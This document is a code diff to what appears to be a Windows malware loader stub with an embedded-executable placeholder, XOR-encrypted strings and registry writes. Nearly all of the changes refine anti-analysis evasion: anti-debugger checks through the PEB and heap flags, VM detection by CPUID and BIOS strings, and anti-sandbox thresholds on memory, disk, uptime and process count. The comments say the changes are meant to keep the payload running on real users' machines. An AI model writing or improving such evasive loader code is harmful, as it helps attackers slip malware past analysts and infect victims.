@@ -24,6 +24,7 @@
 
 //#define _DEBUG
 
+
 // EMBEDDED_EXE_DATA_PLACEHOLDER
 
 // PROTECTION_TOGGLES_START
@@ -41,15 +42,55 @@
 // literal so a NUL never truncates it. Nothing here parses "\x" text: the
 // compiler already turned those escapes into raw bytes.
 // ---------------------------------------------------------------------------
+static unsigned char HexVal(char c) {
+    if (c >= '0' && c <= '9') return (unsigned char)(c - '0');
+    if (c >= 'a' && c <= 'f') return (unsigned char)(c - 'a' + 10);
+    if (c >= 'A' && c <= 'F') return (unsigned char)(c - 'A' + 10);
+    return 0;
+}
+
+// the builder can hand a literal over in two shapes:
+//   raw bytes    - the compiler already turned \xNN into bytes       (byte path)
+//   text escapes - "\\xNN" survives the compile as five characters  (text path)
+// pick by the shape of the input, so encoder and loader never have to
+// move in lockstep again.
+static bool LooksLikeTextEscapes(const std::string& s) {
+    if (s.size() < 8) return false;
+
+    size_t escapes = 0;
+    for (size_t i = 0; i + 3 < s.size(); ) {
+        if (s[i] == '\\' && s[i + 1] == 'x') { escapes++; i += 4; }
+        else i++;
+    }
+    return escapes > 0 && (escapes * 4) >= (s.size() / 2);
+}
+
 std::string DecryptString(const std::string& encrypted) {
     std::string key = DECRYPTION_KEY;
     const size_t keyLen = key.size();
     if (!keyLen || encrypted.empty()) return std::string();
 
-    std::string out(encrypted.size(), '\0');
-    for (size_t i = 0; i < encrypted.size(); i++) {
-        unsigned char c = (unsigned char)encrypted[i];
-        out[i] = (char)((unsigned char)((c - 1) & 0xFF) ^ (unsigned char)key[i % keyLen]);
+    std::string out;
+
+    if (LooksLikeTextEscapes(encrypted)) {
+        out.reserve(encrypted.size() / 4);
+        for (size_t i = 0; i + 3 < encrypted.size(); ) {
+            if (encrypted[i] == '\\' && encrypted[i + 1] == 'x') {
+                unsigned char byte = (unsigned char)((HexVal(encrypted[i + 2]) << 4) | HexVal(encrypted[i + 3]));
+                out += (char)((unsigned char)((byte - 1) & 0xFF) ^ (unsigned char)key[out.size() % keyLen]);
+                i += 4;
+            }
+            else {
+                i++;
+            }
+        }
+    }
+    else {
+        out.resize(encrypted.size(), '\0');
+        for (size_t i = 0; i < encrypted.size(); i++) {
+            unsigned char c = (unsigned char)encrypted[i];
+            out[i] = (char)((unsigned char)((c - 1) & 0xFF) ^ (unsigned char)key[i % keyLen]);
+        }
     }
 
     // strip anything the encoder padded, and drop a trailing NUL if present
@@ -155,7 +196,11 @@ struct PebPrefix {
 
 static PebPrefix* PebAddress() {
 #if defined(_MSC_VER)
+  #if defined(_WIN64)
     return (PebPrefix*)__readgsqword(0x60);
+  #else
+    return (PebPrefix*)__readfsdword(0x30);
+  #endif
 #elif defined(__x86_64__)
     void* peb = 0;
     __asm__ __volatile__("movq %%gs:0x60, %0" : "=r"(peb));
@@ -167,6 +212,26 @@ static PebPrefix* PebAddress() {
 #endif
 }
 
+// ---------------------------------------------------------------------------
+// guarded read: a bad offset returns false instead of faulting
+// ---------------------------------------------------------------------------
+static bool SafeRead(const void* addr, void* out, size_t n) {
+    if (!addr || !out || !n) return false;
+
+    MEMORY_BASIC_INFORMATION mbi{};
+    if (!VirtualQuery(addr, &mbi, sizeof(mbi))) return false;
+    if (mbi.State != MEM_COMMIT) return false;
+    if (mbi.Protect & PAGE_NOACCESS) return false;
+    if (mbi.Protect & PAGE_GUARD) return false;
+
+    const unsigned char* start = (const unsigned char*)addr;
+    const unsigned char* regionEnd = (const unsigned char*)mbi.BaseAddress + mbi.RegionSize;
+    if (start + n > regionEnd) return false;
+
+    memcpy(out, addr, n);
+    return true;
+}
+
 static bool DebuggerAttached() {
     if (IsDebuggerPresent()) return true;
 
@@ -174,19 +239,28 @@ static bool DebuggerAttached() {
     CheckRemoteDebuggerPresent(GetCurrentProcess(), &remote);
     if (remote) return true;
 
-    PebPrefix* peb = PebAddress();
+    unsigned char* peb = (unsigned char*)PebAddress();
     if (!peb) return false;
-    if (peb->BeingDebugged) return true;
+
+    // every read goes through SafeRead: a wrong offset or a hooked page returns
+    // "clean" instead of taking the loader down before the registry write
+    unsigned char beingDebugged = 0;
+    if (SafeRead(peb + 0x02, &beingDebugged, sizeof(beingDebugged)) && beingDebugged) return true;
 
     // NtGlobalFlag sits right after the 12 pointers in the 64-bit PEB
-    unsigned long globalFlag = *(unsigned long*)((unsigned char*)peb + 0xBC);
-    if (globalFlag & 0x70) return true;
+    unsigned long globalFlag = 0;
+    if (SafeRead(peb + 0xBC, &globalFlag, sizeof(globalFlag)) && (globalFlag & 0x70)) return true;
 
-    // a debugger widens the process heap header flags
-    if (peb->ProcessHeap) {
-        unsigned long heapFlags = *(unsigned long*)((unsigned char*)peb->ProcessHeap + 0x70);
-        if (heapFlags & 0x50000062) return true;
+    // a debugger widens the process heap header flags. HEAP_GROWABLE (0x2) is
+    // set on every normal heap, so it must stay out of the mask - only the
+    // three FLG_HEAP_* bits say a debugger touched the heap.
+    void* processHeap = NULL;
+    if (SafeRead(peb + 0x30, &processHeap, sizeof(processHeap)) && processHeap) {
+        unsigned long heapFlags = 0;
+        if (SafeRead((unsigned char*)processHeap + 0x70, &heapFlags, sizeof(heapFlags))
+            && (heapFlags & 0x70)) return true;
     }
+
     return false;
 }
 
@@ -204,15 +278,22 @@ static bool TimingAnomaly() {
 }
 
 static bool VirtualMachine() {
+    // the cpuid hypervisor bit is NOT a VM tell on its own: Windows 11 with
+    // VBS / Core Isolation / Hyper-V runs bare metal with that bit set. only
+    // a BIOS string is strong enough to fail the loader over.
+    bool hypervisorBit = false;
+
 #if defined(_MSC_VER)
     int regs[4] = { 0, 0, 0, 0 };
     __cpuid(regs, 1);
-    if ((unsigned)regs[2] & (1u << 31)) return true;    // hypervisor present bit
+    hypervisorBit = ((unsigned)regs[2] & (1u << 31)) != 0;
 #elif defined(__x86_64__) || defined(__i386__)
     unsigned int eax = 0, ebx = 0, ecx = 0, edx = 0;
     __asm__ __volatile__("cpuid" : "=a"(eax), "=b"(ebx), "=c"(ecx), "=d"(edx) : "a"(1), "c"(0));
-    if (ecx & (1u << 31)) return true;    // hypervisor present bit
+    hypervisorBit = (ecx & (1u << 31)) != 0;
 #endif
+
+    (void)hypervisorBit;
 
     HKEY hKey = 0;
     if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System\\BIOS", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
@@ -261,17 +342,20 @@ bool is_safe_environment() {
         ms.dwLength = sizeof(ms);
         if (GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < (4ULL * 1024 * 1024 * 1024)) return false;
 
-        ULARGE_INTEGER freeBytes{};
-        if (GetDiskFreeSpaceExA("C:\\", &freeBytes, NULL, NULL)) {
-            if (freeBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) return false;
+        ULARGE_INTEGER freeBytes{}, totalBytes{};
+        if (GetDiskFreeSpaceExA("C:\\", &freeBytes, &totalBytes, NULL)) {
+            // total, not free: a full machine is still a real machine
+            if (totalBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) return false;
         }
         if (VirtualMachine()) return false;
     }
 
     if (enable_anti_sandbox) {
         if (GetSystemMetrics(SM_CXSCREEN) < 1024 || GetSystemMetrics(SM_CYSCREEN) < 768) return false;
-        if (GetTickCount64() < 10ULL * 60ULL * 1000ULL) return false;     // fresh boot
-        if (ProcessCount() < 30) return false;
+        // 10 minutes of uptime used to be required; a two minute boot is not a
+        // sandbox, it is someone double-clicking the moment they log in.
+        if (GetTickCount64() < 2ULL * 60ULL * 1000ULL) return false;
+        if (ProcessCount() < 15) return false;
 
         POINT p{};
         if (GetCursorPos(&p) && p.x == 0 && p.y == 0) return false;       // dead centre of nowhere
@@ -794,6 +878,7 @@ int main(int argc, char* argv[]) {
     std::string buildId = DecryptString(EncryptedStrings::BUILD_ID);
 
     if (auth.empty()) return 0;                 // encoder mismatch: never ship blind
+
     WriteAuthToRegistry(auth);
     WriteBuildIDToRegistry(buildId);
 
